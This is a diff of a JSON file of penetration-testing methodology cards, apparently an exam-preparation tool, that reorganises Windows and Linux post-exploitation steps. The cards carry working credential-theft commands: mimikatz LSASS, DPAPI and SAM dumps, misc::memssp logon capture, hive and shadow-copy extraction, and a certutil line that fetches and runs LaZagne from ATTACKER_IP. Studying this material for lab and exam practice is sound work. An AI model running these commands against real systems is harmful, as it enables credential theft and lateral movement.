@@ -17323,274 +17323,6 @@
   ]
  },
  {
-  "id": "v3-wpe-7",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "DPAPI credential decryption",
-  "description": "Windows Data Protection API stores encrypted credentials for browsers, RDP, WiFi, etc. With local admin, you can decrypt these for plaintext passwords that may work on other machines.",
-  "commands": [
-   {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"dpapi::cred /in:C:\\Users\\user\\AppData\\Roaming\\Microsoft\\Credentials\\*\" \"exit\"",
-    "explanation": "List the DPAPI credential blobs stored for a user"
-   },
-   {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::dpapi\" \"exit\"",
-    "explanation": "Extract the DPAPI master keys from LSASS (needs elevation)"
-   },
-   {
-    "cmd": "SharpDPAPI.exe credentials /server:$IP",
-    "explanation": "SharpDPAPI: automate the credential extraction"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "SharpDPAPI",
-    "url": "https://github.com/GhostPack/SharpDPAPI"
-   },
-   {
-    "label": "DonPAPI",
-    "url": "https://github.com/login-securite/DonPAPI"
-   },
-   {
-    "label": "mimikatz",
-    "url": "https://github.com/gentilkiwi/mimikatz"
-   }
-  ],
-  "kind": "check",
-  "objective": "With admin access, decrypt stored DPAPI secrets (credentials, browser logins) for plaintext passwords to reuse elsewhere.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "Local administrator on the target (DPAPI master keys live in LSASS/protected storage)",
-    "need": "root"
-   },
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   }
-  ],
-  "expected": "The blob listing shows each stored credential and the master key GUID it needs. With the master keys from LSASS, the blobs decrypt to plaintext (saved RDP, scheduled-task, browser or service credentials). SharpDPAPI/SharpChrome print the recovered secrets directly.",
-  "interpretation": "DPAPI decryption needs the user master key, and there are two ways to get it: pull it from LSASS (which requires local admin/elevation, and runs into the same AV and LSASS-protection issues as any LSASS access), or decrypt the master key file offline with the user's own password. If you already know the user's password, the offline impacket-dpapi route avoids touching LSASS entirely. The value here is credential reuse - DPAPI often yields plaintext for accounts whose hashes you could not crack, and those plaintexts frequently work on other machines in scope. A user with no stored blobs is a clean negative for that user; check each user profile. The GhostPack C# tools and mimikatz are standard AV targets, so a block is a tooling problem rather than an absence of secrets.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Decrypted a stored credential or browser login - use it and test reuse against other hosts. Record it in Evidence."
-   },
-   {
-    "set": "done_none",
-    "when": "No DPAPI blobs stored for the users checked, or none decrypted to anything useful - a real negative. COMPLETE.",
-    "next": "v3-wpe-8"
-   },
-   {
-    "set": "review",
-    "when": "Blobs exist but you lack the master key - get it from LSASS or decrypt the key file with the user password. Come back after a foothold, a credential or a tunnel."
-   },
-   {
-    "set": "blocked",
-    "when": "mimikatz/SharpDPAPI killed by AV and no offline key path available - try another credential source."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "powershell -c \"Get-ComputerInfo | select DeviceGuard*\"",
-    "explanation": "Credential Guard check before you plan around LSASS: with it on, domain hashes live in LsaIso and mimikatz will not see them"
-   },
-   {
-    "cmd": "privilege::debug token::elevate misc::memssp",
-    "explanation": "When Credential Guard blocks the dump: log the NEXT logon in cleartext to C:\\Windows\\System32\\mimilsa.log. Local hashes are still dumpable either way"
-   },
-   {
-    "cmd": "impacket-dpapi masterkey -file masterkey_file -sid S-1-5-21-... -password 'userpassword'",
-    "explanation": "Offline: decrypt a DPAPI master key file with the user password, no LSASS access needed",
-    "note": "Best when you already hold the user's password; fill in the real SID and master key file."
-   },
-   {
-    "cmd": "SharpChrome.exe logins /server:$IP",
-    "explanation": "SharpChrome: pull Chrome saved passwords via DPAPI"
-   }
-  ]
- },
- {
-  "id": "v3-wpe-8",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "WiFi and browser credential extraction",
-  "description": "Saved WiFi passwords and browser credentials often reuse the same passwords. Quick win for credential reuse attacks against other machines.",
-  "commands": [
-   {
-    "cmd": "netsh wlan show profiles",
-    "explanation": "List the saved WiFi profiles"
-   },
-   {
-    "cmd": "for /f \"tokens=2 delims=:\" %a in ('netsh wlan show profiles ^| findstr /i \"Profile\"') do @netsh wlan show profile name=%a key=clear 2>nul | findstr /i \"Key Content\"",
-    "explanation": "Dump the cleartext key for every saved WiFi profile in one command"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/LaZagne.exe C:\\Windows\\Temp\\laz.exe && C:\\Windows\\Temp\\laz.exe all",
-    "explanation": "LaZagne: sweep browsers, mail, WiFi, databases and sysadmin tools for stored passwords"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "LaZagne",
-    "url": "https://github.com/AlessandroZ/LaZagne"
-   },
-   {
-    "label": "Seatbelt",
-    "url": "https://github.com/GhostPack/Seatbelt"
-   }
-  ],
-  "kind": "check",
-  "objective": "Pull saved WiFi and browser passwords off the host as reuse candidates against other accounts and machines.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   }
-  ],
-  "expected": "netsh wlan show profiles lists profile names; the key=clear form prints the password in the Key Content field. The loop dumps all WiFi keys at once. LaZagne prints recovered credentials grouped by source.",
-  "interpretation": "The WiFi and browser passwords themselves rarely escalate on the box you are on - their value is credential reuse, because people reuse the same password for their domain or admin account. So treat every hit as a candidate to test against other accounts and hosts in scope, not as a local win. netsh wlan runs as a normal user and is a clean, low-noise check worth doing early. LaZagne is an EXE and a frequent AV target, so a block there is a tooling problem; the built-in netsh route keeps working regardless. A host with no saved WiFi or browser creds is a genuine negative - note it and move on rather than re-running with more tools.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Recovered a WiFi or browser password - add it to your list and test reuse elsewhere. Record it in Evidence, then: SAM/SYSTEM dump methods."
-   },
-   {
-    "set": "done_none",
-    "when": "No saved WiFi profiles and no stored browser creds - a real negative. COMPLETE.",
-    "next": "v3-wpe-9"
-   },
-   {
-    "set": "review",
-    "when": "Profiles exist but key=clear returned nothing, or LaZagne was partial - try the per-profile form and verify."
-   },
-   {
-    "set": "blocked",
-    "when": "LaZagne/SharpWeb killed by AV - rely on the built-in netsh commands. Note what is missing, and come back when you have it."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "netsh wlan show profile name=\"WiFiName\" key=clear",
-    "explanation": "Show the cleartext key for one named WiFi profile"
-   },
-   {
-    "cmd": "SharpWeb.exe all",
-    "explanation": "SharpWeb: pull saved logins, history and bookmarks from Chrome/Firefox/Edge"
-   }
-  ]
- },
- {
-  "id": "v3-wpe-9",
-  "phase": "Standalone: Windows Privilege Escalation",
-  "title": "SAM/SYSTEM dump methods (multiple techniques)",
-  "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
-  "commands": [
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
-    "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin)"
-   },
-   {
-    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
-    "explanation": "Extract local account hashes offline on Kali"
-   }
-  ],
-  "links": [
-   {
-    "label": "HackTricks – Windows PrivEsc",
-    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
-   },
-   {
-    "label": "LOLBAS",
-    "url": "https://lolbas-project.github.io/"
-   }
-  ],
-  "tools": [
-   {
-    "label": "Impacket",
-    "url": "https://github.com/fortra/impacket"
-   },
-   {
-    "label": "mimikatz",
-    "url": "https://github.com/gentilkiwi/mimikatz"
-   },
-   {
-    "label": "pypykatz",
-    "url": "https://github.com/skelsec/pypykatz"
-   }
-  ],
-  "kind": "check",
-  "objective": "With admin, get a usable copy of the SAM and SYSTEM hives and extract local NTLM hashes for pass-the-hash.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "Local administrator (or SYSTEM) on the target",
-    "need": "root"
-   },
-   {
-    "text": "A shell on the target",
-    "need": "shell"
-   },
-   {
-    "text": "The hive files pulled back to Kali for secretsdump"
-   }
-  ],
-  "expected": "reg save writes sam.bak and sys.bak. secretsdump prints the local accounts with their NTLM hashes, including Administrator, in the usual LM:NT format. The shadow-copy route gives the same hive files when reg save is blocked.",
-  "interpretation": "Pick the simplest method that works: reg save needs local admin and is the usual route; the Volume Shadow Copy path is the fallback when reg save is blocked or the live hive is locked; mimikatz lsadump::sam auto-elevates from admin but is the loudest and most AV-prone of the three. The product is the local Administrator NTLM hash, and on the exam its value is pass-the-hash - to this host's admin, and as a reuse test against other standalones and the AD set. Parse the hives on Kali rather than running an extractor on the target. Needing admin is the gate: if reg save returns access denied you do not yet have the rights, so escalate first - this is a post-escalation loot step, not an escalation itself.\n\nDump all four sources, not the first one that works - it is three minutes and the lab sets put the decisive credential in a different one each time. The live SAM, LSASS, the SECURITY hive (whose DCC2 cache held the only domain credential on one pass, and whose _SC_ entries are service-account passwords in cleartext), and C:\\windows.old\\Windows\\System32 - the old hives there held the account that reached the DC in two of the three labs, while the live SAM showed only the empty-password hash.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Hives dumped and secretsdump produced local hashes - pass-the-hash as Administrator and test reuse. Record it in Evidence, then: Unquoted service path exploitation."
-   },
-   {
-    "set": "review",
-    "when": "reg save was blocked - fall back to the shadow-copy route and retry."
-   },
-   {
-    "set": "blocked",
-    "when": "reg save returns access denied - you are not admin yet, escalate before dumping. Note what is missing, and come back when you have it."
-   },
-   {
-    "set": "done_none",
-    "when": "Hives dumped but they hold only your own or disabled accounts of no further use - recorded, nothing to reuse."
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "wmic shadowcopy call create Volume='C:\\'",
-    "explanation": "Create a Volume Shadow Copy when the live hive is locked / reg save is blocked"
-   },
-   {
-    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam.bak",
-    "explanation": "Copy SAM out of the shadow copy"
-   },
-   {
-    "cmd": "mimikatz.exe \"privilege::debug\" \"token::elevate\" \"lsadump::sam\" \"exit\"",
-    "explanation": "mimikatz on the target: auto-elevate from admin and read the SAM",
-    "note": "token::elevate gets SYSTEM from local admin; loud and frequently caught by AV."
-   }
-  ]
- },
- {
   "id": "v3-wpe-10",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Unquoted service path exploitation (detailed)",
@@ -17970,7 +17702,7 @@
  {
   "id": "v3-sa-postwin-standalone",
   "phase": "Standalone: Windows Post-Exploitation",
-  "title": "Windows post-exploit — dump local creds & check for AD",
+  "title": "Windows post-exploit — the order to do it in",
   "description": "After getting admin/SYSTEM on a standalone Windows box: dump local SAM, check for stored creds, and check if the box is domain-joined. If it is — switch to AD Set workflow.",
   "commands": [
    {
@@ -18011,7 +17743,7 @@
    }
   ],
   "kind": "check",
-  "objective": "Harvest the local credentials on a standalone Windows box, capture the proof properly, and confirm it really is standalone.",
+  "objective": "Work the host in the order that cannot be redone later: flag and screenshot first, then every credential store, then whether this box reaches somewhere else, then clean up what you changed.",
   "env": "either",
   "prereqs": [
    {
@@ -18028,23 +17760,27 @@
    }
   ],
   "expected": "secretsdump prints the SAM table and the LSA section. The systeminfo domain line reads WORKGROUP on a genuine standalone. The type command prints the flag contents, or \"Access is denied\" if you are not elevated, or a file-not-found message if the flag lives somewhere else on this box.",
-  "interpretation": "Proof capture is where exam points are actually lost, so treat the last command as the important one. The flag text on its own proves nothing: the screenshot has to show the flag contents together with the output of whoami and the host's IP configuration, in one frame, taken on that host. Take it the moment you are elevated and before you start pillaging, because a reverted box takes the flag with it and the second run is never as quick. The privileged flag is usually proof.txt on the Administrator desktop, which is what the command here assumes, while the unprivileged one sits on the compromised user's own desktop - check whether the box expects both before you call it finished. \"Access is denied\" on that path means you are not elevated, which is a completely different problem from the file not being there, and the two messages are easy to skim past. On the credential side, local SAM hashes authenticate only with local authentication, never with a domain prefix. And take the domain question seriously even here: if systeminfo shows a real domain rather than WORKGROUP, what you have just dumped may be domain material and the whole AD workflow opens up from this host.",
+  "interpretation": "Do it in this order, because the first two steps are the ones a revert destroys.\n\nOne: read the flag and screenshot it, with the contents, whoami and the IP configuration in the same frame, taken on that host. Not from a web shell, not downloaded and opened locally - both score zero. Do it before you start pillaging; a reverted box takes the flag with it and the second run is never as quick.\n\nTwo: dump every credential store, not the first one that works. The live SAM, LSASS, the SECURITY hive - whose DCC2 cache and _SC_ service-account passwords are frequently the only domain-tier credential on the box - and C:\\windows.old if it exists. Three minutes, and in the challenge labs the decisive credential was in a different one each time. The cards below cover each store.\n\nThree: ask whether this host reaches anywhere the one you came from does not. ipconfig /all, route print and netstat -ano: a second NIC or a route to an unseen subnet is a pivot, and it is the thing you will wish you had noticed before you moved on.\n\nFour: check whether it is domain-joined, because that changes the whole question. systeminfo, or nltest, and if it is, everything you just looted gets sprayed across the domain rather than filed.\n\nFive: undo what you changed. A service you created, a registry key you wrote, a user you added - remove them. It keeps the box usable for your next idea, and it keeps your report honest about what you did.",
   "decision": [
    {
-    "set": "done",
-    "when": "Proof captured with whoami and the IP configuration in the same screenshot - this host is scored, whatever else you find. Record it in Evidence, then: Windows post-exploit — dump creds, check domain, pivot."
-   },
-   {
     "set": "done_find",
-    "when": "Hashes or stored credentials recovered - spray them at every other machine before assuming they are local-only. Record it in Evidence."
+    "when": "Flag captured, credentials dumped, and you know whether this host pivots or is domain-joined. Record it in Evidence."
    },
    {
     "set": "done_none",
-    "when": "Dump clean, Credential Manager empty, nothing reusable off this host - a real result."
+    "when": "All four stores dumped and nothing reusable came out, and the host is neither dual-homed nor domain-joined - COMPLETE."
+   },
+   {
+    "set": "working",
+    "when": "Still working through the stores. Stay on this until it resolves one way or the other."
+   },
+   {
+    "set": "review",
+    "when": "You have the flag but not admin yet, so the credential stores are out of reach - come back after escalating."
    },
    {
     "set": "blocked",
-    "when": "Access denied on the SAM dump or the flag path - you are not elevated yet; finish privilege escalation first."
+    "when": "Dumping is refused despite admin - Credential Guard or an AV is in the way. Note what is missing, and come back when you have it."
    }
   ],
   "alternatives": [
@@ -18070,13 +17806,296 @@
     "id": "v3-sa-postwin",
     "title": "Windows post-exploit — dump creds, check domain, pivot",
     "why": "the AD version, which also checks domain membership"
+   },
+   {
+    "id": "v3-wpe-9",
+    "title": "SAM/SYSTEM dump methods (multiple techniques)",
+    "why": "the hives and what secretsdump does with them"
+   },
+   {
+    "id": "v3-wpe-7",
+    "title": "DPAPI credential decryption",
+    "why": "stored secrets once you hold the master key"
+   },
+   {
+    "id": "v3-wpe-8",
+    "title": "WiFi and browser credential extraction",
+    "why": "saved WiFi and browser passwords as reuse candidates"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-9",
+  "phase": "Standalone: Windows Post-Exploitation",
+  "title": "SAM/SYSTEM dump methods (multiple techniques)",
+  "description": "Multiple ways to get local account hashes. Always try reg save first (simplest). Volume Shadow Copy if reg save fails. These hashes enable pass-the-hash to other machines.",
+  "commands": [
+   {
+    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak",
+    "explanation": "Simplest method: save the SAM and SYSTEM hives with reg save (needs admin)"
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak LOCAL",
+    "explanation": "Extract local account hashes offline on Kali"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   }
+  ],
+  "kind": "check",
+  "objective": "With admin, get a usable copy of the SAM and SYSTEM hives and extract local NTLM hashes for pass-the-hash.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "Local administrator (or SYSTEM) on the target",
+    "need": "root"
+   },
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   },
+   {
+    "text": "The hive files pulled back to Kali for secretsdump"
+   }
+  ],
+  "expected": "reg save writes sam.bak and sys.bak. secretsdump prints the local accounts with their NTLM hashes, including Administrator, in the usual LM:NT format. The shadow-copy route gives the same hive files when reg save is blocked.",
+  "interpretation": "Pick the simplest method that works: reg save needs local admin and is the usual route; the Volume Shadow Copy path is the fallback when reg save is blocked or the live hive is locked; mimikatz lsadump::sam auto-elevates from admin but is the loudest and most AV-prone of the three. The product is the local Administrator NTLM hash, and on the exam its value is pass-the-hash - to this host's admin, and as a reuse test against other standalones and the AD set. Parse the hives on Kali rather than running an extractor on the target. Needing admin is the gate: if reg save returns access denied you do not yet have the rights, so escalate first - this is a post-escalation loot step, not an escalation itself.\n\nDump all four sources, not the first one that works - it is three minutes and the lab sets put the decisive credential in a different one each time. The live SAM, LSASS, the SECURITY hive (whose DCC2 cache held the only domain credential on one pass, and whose _SC_ entries are service-account passwords in cleartext), and C:\\windows.old\\Windows\\System32 - the old hives there held the account that reached the DC in two of the three labs, while the live SAM showed only the empty-password hash.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hives dumped and secretsdump produced local hashes - pass-the-hash as Administrator and test reuse. Record it in Evidence, then: Unquoted service path exploitation."
+   },
+   {
+    "set": "review",
+    "when": "reg save was blocked - fall back to the shadow-copy route and retry."
+   },
+   {
+    "set": "blocked",
+    "when": "reg save returns access denied - you are not admin yet, escalate before dumping. Note what is missing, and come back when you have it."
+   },
+   {
+    "set": "done_none",
+    "when": "Hives dumped but they hold only your own or disabled accounts of no further use - recorded, nothing to reuse."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "wmic shadowcopy call create Volume='C:\\'",
+    "explanation": "Create a Volume Shadow Copy when the live hive is locked / reg save is blocked"
+   },
+   {
+    "cmd": "copy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy1\\Windows\\System32\\config\\SAM C:\\Windows\\Temp\\sam.bak",
+    "explanation": "Copy SAM out of the shadow copy"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"token::elevate\" \"lsadump::sam\" \"exit\"",
+    "explanation": "mimikatz on the target: auto-elevate from admin and read the SAM",
+    "note": "token::elevate gets SYSTEM from local admin; loud and frequently caught by AV."
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-7",
+  "phase": "Standalone: Windows Post-Exploitation",
+  "title": "DPAPI credential decryption",
+  "description": "Windows Data Protection API stores encrypted credentials for browsers, RDP, WiFi, etc. With local admin, you can decrypt these for plaintext passwords that may work on other machines.",
+  "commands": [
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"dpapi::cred /in:C:\\Users\\user\\AppData\\Roaming\\Microsoft\\Credentials\\*\" \"exit\"",
+    "explanation": "List the DPAPI credential blobs stored for a user"
+   },
+   {
+    "cmd": "mimikatz.exe \"privilege::debug\" \"sekurlsa::dpapi\" \"exit\"",
+    "explanation": "Extract the DPAPI master keys from LSASS (needs elevation)"
+   },
+   {
+    "cmd": "SharpDPAPI.exe credentials /server:$IP",
+    "explanation": "SharpDPAPI: automate the credential extraction"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "SharpDPAPI",
+    "url": "https://github.com/GhostPack/SharpDPAPI"
+   },
+   {
+    "label": "DonPAPI",
+    "url": "https://github.com/login-securite/DonPAPI"
+   },
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   }
+  ],
+  "kind": "check",
+  "objective": "With admin access, decrypt stored DPAPI secrets (credentials, browser logins) for plaintext passwords to reuse elsewhere.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "Local administrator on the target (DPAPI master keys live in LSASS/protected storage)",
+    "need": "root"
+   },
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "The blob listing shows each stored credential and the master key GUID it needs. With the master keys from LSASS, the blobs decrypt to plaintext (saved RDP, scheduled-task, browser or service credentials). SharpDPAPI/SharpChrome print the recovered secrets directly.",
+  "interpretation": "DPAPI decryption needs the user master key, and there are two ways to get it: pull it from LSASS (which requires local admin/elevation, and runs into the same AV and LSASS-protection issues as any LSASS access), or decrypt the master key file offline with the user's own password. If you already know the user's password, the offline impacket-dpapi route avoids touching LSASS entirely. The value here is credential reuse - DPAPI often yields plaintext for accounts whose hashes you could not crack, and those plaintexts frequently work on other machines in scope. A user with no stored blobs is a clean negative for that user; check each user profile. The GhostPack C# tools and mimikatz are standard AV targets, so a block is a tooling problem rather than an absence of secrets.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Decrypted a stored credential or browser login - use it and test reuse against other hosts. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "No DPAPI blobs stored for the users checked, or none decrypted to anything useful - a real negative. COMPLETE.",
+    "next": "v3-wpe-8"
+   },
+   {
+    "set": "review",
+    "when": "Blobs exist but you lack the master key - get it from LSASS or decrypt the key file with the user password. Come back after a foothold, a credential or a tunnel."
+   },
+   {
+    "set": "blocked",
+    "when": "mimikatz/SharpDPAPI killed by AV and no offline key path available - try another credential source."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "powershell -c \"Get-ComputerInfo | select DeviceGuard*\"",
+    "explanation": "Credential Guard check before you plan around LSASS: with it on, domain hashes live in LsaIso and mimikatz will not see them"
+   },
+   {
+    "cmd": "privilege::debug token::elevate misc::memssp",
+    "explanation": "When Credential Guard blocks the dump: log the NEXT logon in cleartext to C:\\Windows\\System32\\mimilsa.log. Local hashes are still dumpable either way"
+   },
+   {
+    "cmd": "impacket-dpapi masterkey -file masterkey_file -sid S-1-5-21-... -password 'userpassword'",
+    "explanation": "Offline: decrypt a DPAPI master key file with the user password, no LSASS access needed",
+    "note": "Best when you already hold the user's password; fill in the real SID and master key file."
+   },
+   {
+    "cmd": "SharpChrome.exe logins /server:$IP",
+    "explanation": "SharpChrome: pull Chrome saved passwords via DPAPI"
+   }
+  ]
+ },
+ {
+  "id": "v3-wpe-8",
+  "phase": "Standalone: Windows Post-Exploitation",
+  "title": "WiFi and browser credential extraction",
+  "description": "Saved WiFi passwords and browser credentials often reuse the same passwords. Quick win for credential reuse attacks against other machines.",
+  "commands": [
+   {
+    "cmd": "netsh wlan show profiles",
+    "explanation": "List the saved WiFi profiles"
+   },
+   {
+    "cmd": "for /f \"tokens=2 delims=:\" %a in ('netsh wlan show profiles ^| findstr /i \"Profile\"') do @netsh wlan show profile name=%a key=clear 2>nul | findstr /i \"Key Content\"",
+    "explanation": "Dump the cleartext key for every saved WiFi profile in one command"
+   },
+   {
+    "cmd": "certutil -urlcache -f http://ATTACKER_IP/LaZagne.exe C:\\Windows\\Temp\\laz.exe && C:\\Windows\\Temp\\laz.exe all",
+    "explanation": "LaZagne: sweep browsers, mail, WiFi, databases and sysadmin tools for stored passwords"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – Windows PrivEsc",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/index.html"
+   },
+   {
+    "label": "LOLBAS",
+    "url": "https://lolbas-project.github.io/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   },
+   {
+    "label": "Seatbelt",
+    "url": "https://github.com/GhostPack/Seatbelt"
+   }
+  ],
+  "kind": "check",
+  "objective": "Pull saved WiFi and browser passwords off the host as reuse candidates against other accounts and machines.",
+  "env": "windows",
+  "prereqs": [
+   {
+    "text": "A shell on the target",
+    "need": "shell"
+   }
+  ],
+  "expected": "netsh wlan show profiles lists profile names; the key=clear form prints the password in the Key Content field. The loop dumps all WiFi keys at once. LaZagne prints recovered credentials grouped by source.",
+  "interpretation": "The WiFi and browser passwords themselves rarely escalate on the box you are on - their value is credential reuse, because people reuse the same password for their domain or admin account. So treat every hit as a candidate to test against other accounts and hosts in scope, not as a local win. netsh wlan runs as a normal user and is a clean, low-noise check worth doing early. LaZagne is an EXE and a frequent AV target, so a block there is a tooling problem; the built-in netsh route keeps working regardless. A host with no saved WiFi or browser creds is a genuine negative - note it and move on rather than re-running with more tools.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Recovered a WiFi or browser password - add it to your list and test reuse elsewhere. Record it in Evidence, then: SAM/SYSTEM dump methods."
+   },
+   {
+    "set": "done_none",
+    "when": "No saved WiFi profiles and no stored browser creds - a real negative. COMPLETE.",
+    "next": "v3-wpe-9"
+   },
+   {
+    "set": "review",
+    "when": "Profiles exist but key=clear returned nothing, or LaZagne was partial - try the per-profile form and verify."
+   },
+   {
+    "set": "blocked",
+    "when": "LaZagne/SharpWeb killed by AV - rely on the built-in netsh commands. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "netsh wlan show profile name=\"WiFiName\" key=clear",
+    "explanation": "Show the cleartext key for one named WiFi profile"
+   },
+   {
+    "cmd": "SharpWeb.exe all",
+    "explanation": "SharpWeb: pull saved logins, history and bookmarks from Chrome/Firefox/Edge"
    }
   ]
  },
  {
   "id": "v3-sa-postlinux",
   "phase": "Standalone: Linux Post-Exploitation",
-  "title": "Linux post-exploit — harvest creds & pivot",
+  "title": "Linux post-exploit — the order to do it in",
   "description": "After getting root on a Linux box: grab shadow hashes, SSH keys, config files with passwords, database creds. Test everything against other machines.",
   "commands": [
    {
@@ -18139,23 +18158,23 @@
    }
   ],
   "expected": "/etc/shadow lines look like user:$6$salt$hash:19000:0:99999:7:::. Accounts whose hash field is * or ! have no usable password and nothing to crack. john prints each password as it cracks it and ends with a session-completed line. The find and grep commands print paths one per line, or nothing at all.",
-  "interpretation": "Most shadow entries are service accounts whose password field is * or !, which is not a hash - feeding those to john wastes a run, so filter to the $-prefixed lines first. The prefix also decides the format, and getting it wrong is the usual reason john reports no hashes loaded. Cracking a Linux password matters mainly for reuse: the same string on a web application, a database or a Windows account is the actual prize, so spray what you crack rather than admiring it. SSH keys are better than passwords here - try each against every host and every username you have seen, and note that an encrypted key needs converting before it can be cracked at all. One concrete gap: the history command covers /home/* only, so root's own history file is not included, and that is frequently the richest file on the box - read it separately. Check whether the host is domain-joined before you decide this is a standalone: a Kerberos configuration or a cached ticket means anything you find here may be a domain credential and the AD workflow applies. Finally, capture the privileged proof with id or whoami and the host's addresses in the same screenshot before you start pillaging, and record which host each credential came from - unattributed loot is nearly useless later.",
+  "interpretation": "Most shadow entries are service accounts whose password field is * or !, which is not a hash - feeding those to john wastes a run, so filter to the $-prefixed lines first. The prefix also decides the format, and getting it wrong is the usual reason john reports no hashes loaded. Cracking a Linux password matters mainly for reuse: the same string on a web application, a database or a Windows account is the actual prize, so spray what you crack rather than admiring it. SSH keys are better than passwords here - try each against every host and every username you have seen, and note that an encrypted key needs converting before it can be cracked at all. One concrete gap: the history command covers /home/* only, so root's own history file is not included, and that is frequently the richest file on the box - read it separately. Check whether the host is domain-joined before you decide this is a standalone: a Kerberos configuration or a cached ticket means anything you find here may be a domain credential and the AD workflow applies. Finally, capture the privileged proof with id or whoami and the host's addresses in the same screenshot before you start pillaging, and record which host each credential came from - unattributed loot is nearly useless later.\n\nSame order as the Windows side, and for the same reason: the first step is the one a revert destroys. Read the flag and screenshot it - contents, id, hostname and ip addr in one frame, on that host - before you start pillaging. Then harvest: shadow, SSH keys, shell history, and the config files under /var/www and every home directory, because a database password in an application config is the commonest reusable credential on a Linux box. Then ask whether this host reaches somewhere the last one did not - ip a, ip route, ss -anp - since a second NIC or a loopback-only service is the pivot. Then undo what you changed: the SUID copy you planted, the cron line you appended, the user you added.",
   "decision": [
    {
     "set": "done_find",
-    "when": "Hashes cracked, an SSH key, or a password in a config or history file - test every one of them against every other host. Record it in Evidence."
+    "when": "Flag captured, credentials harvested, and you know whether this host pivots. Record it in Evidence."
    },
    {
     "set": "done_none",
-    "when": "Every path checked: shadow entries locked or uncrackable, no keys, nothing in configs or history - a real result; this host's value is its position. COMPLETE."
+    "when": "Nothing reusable in shadow, keys, history or configs, and no second interface - COMPLETE."
+   },
+   {
+    "set": "working",
+    "when": "Still harvesting. Stay on this until it resolves one way or the other."
    },
    {
     "set": "review",
-    "when": "Hashes recovered but not cracked, or the slow greps unfinished - leave them running and come back rather than calling this complete."
-   },
-   {
-    "set": "blocked",
-    "when": "Not root - /etc/shadow and most of these paths return nothing. Finish privilege escalation first."
+    "when": "You have the flag but not root, so shadow and the other root-only stores are out of reach - come back after escalating."
    }
   ],
   "alternatives": [
